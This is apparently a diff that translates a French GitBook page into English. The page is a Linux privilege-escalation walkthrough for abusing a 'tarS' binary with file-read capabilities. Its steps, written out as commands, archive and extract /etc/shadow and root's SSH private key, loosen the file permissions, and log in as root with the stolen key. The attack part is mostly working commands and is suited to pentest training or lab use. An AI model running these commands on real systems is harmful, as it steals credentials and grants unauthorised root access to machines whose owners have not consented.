@@ -2,27 +2,27 @@
 icon: spinner
 ---
 
-# Capacités (tarS) - Élévation de privilèges Linux
+# Capabilities (tarS) - Linux Privilege Escalation
 
-## Élévation de privilèges (Capabilities)
+## Privilege Escalation (Capabilities)
 
 ```bash
 getcap -r / 2>/dev/null
 ```
 
-Utilisez la commande `getcap` pour explorer les capacités du système. Identifiez une capacité qui permet de lister tous les documents du système.
+Use the `getcap` command to explore system capabilities. Identify an ability to list all documents in the system.
 
 <figure><img src="../../.gitbook/assets/image (1749).png" alt=""><figcaption></figcaption></figure>
 
-**Capture du fichier /etc/shadow avec tar**
+** Capture /etc/shadow file with tar**
 
-Créez un dossier dans le répertoire /tmp et incluez le fichier /etc/shadow avec la commande suivante :
+Create a folder in the /tmp directory and include the /etc/shadow file with the following command:
 
 ```bash
 tarS -cvf shadow.tar /etc/shadow
 ```
 
-Décompressez l'archive dans le répertoire /tmp. En tant que créateur, modifiez les droits pour pouvoir visualiser le contenu du fichier /etc/shadow.
+Uncompress the archive in the /tmp directory. As a creator, modify the rights to view the contents of /etc/shadow.
 
 ```bash
 tar -xvf /tmp/shadow.tar -C /tmp/
@@ -31,9 +31,9 @@ chmod 644 /tmp/etc/shadow
 
 <figure><img src="../../.gitbook/assets/image (1750).png" alt=""><figcaption></figcaption></figure>
 
-**Capture de la clé privée .ssh avec tar**
+**Capture of private key .ssh with tar**
 
-Capturez la clé privée .ssh de l'utilisateur root avec la commande suivante :
+Capture the .ssh private key of the root user with the following command:
 
 ```bash
 tarS -cvf id_rsa.tar /root/.ssh/id_rsa
@@ -41,9 +41,9 @@ tarS -cvf id_rsa.tar /root/.ssh/id_rsa
 
 <figure><img src="../../.gitbook/assets/image (1751).png" alt=""><figcaption></figcaption></figure>
 
-**Connexion SSH avec la clé privée capturée:**
+**SSH connection with captured private key:**
 
-Utilisez la clé privée capturée pour établir une connexion SSH à l'utilisateur root sur la machine locale.
+Use the captured private key to establish an SSH connection to the root user on the local machine.
 
 ```bash
 ssh -i id_rsa root@localhost -p 2082
